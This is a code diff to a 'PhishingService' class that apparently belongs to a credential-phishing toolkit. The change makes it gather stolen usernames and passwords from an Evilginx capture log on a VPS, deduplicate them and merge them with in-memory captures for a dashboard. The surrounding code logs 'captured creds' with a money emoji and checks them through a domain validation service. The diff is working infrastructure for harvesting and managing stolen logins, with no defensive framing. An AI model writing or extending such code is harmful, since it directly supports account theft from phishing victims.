@@ -117,8 +117,43 @@ class PhishingService:
         logging.info(f"[+] 💰 PhishingService: Captured creds for {username} from {source}")
 
     def get_captured_credentials(self) -> List[Dict[str, Any]]:
-        """Retrieves all captured credentials."""
-        return self.captured_credentials
+        """Retrieves all captured credentials (from memory and Evilginx JSON)."""
+        import json
+        from datetime import datetime
+        
+        # 1. Fetch from memory
+        creds = list(self.captured_credentials)
+        
+        # 2. Fetch from Evilginx logs (on VPS)
+        app_base = Path(__file__).parent.parent.parent
+        creds_file = app_base / "evilginx2" / "build" / "log" / "captured_creds.json"
+        
+        if creds_file.exists():
+            try:
+                with open(creds_file, 'r') as f:
+                    file_creds = json.load(f)
+                    # Convert file format to dashboard format if needed
+                    for fc in file_creds:
+                        # Deduplication: Check if already in creds (simplified by username/password/source)
+                        exists = any(
+                            c.get("username") == fc.get("username") and 
+                            c.get("password") == fc.get("password") and
+                            c.get("source") == fc.get("source")
+                            for c in creds
+                        )
+                        if not exists:
+                            creds.append({
+                                "username": fc.get("username"),
+                                "password": fc.get("password"),
+                                "source": fc.get("source", "evilginx"),
+                                "captured_at": fc.get("timestamp") or datetime.now().isoformat()
+                            })
+            except Exception as e:
+                logging.error(f"[-] PhishingService: Error reading creds file: {e}")
+
+        # Sort by timestamp (newest first)
+        creds.sort(key=lambda x: x.get("captured_at", ""), reverse=True)
+        return creds
 
     def validate_creds(self, username: str, password: str) -> Dict[str, str]:
         """Validates credentials via Cerberus domain service."""
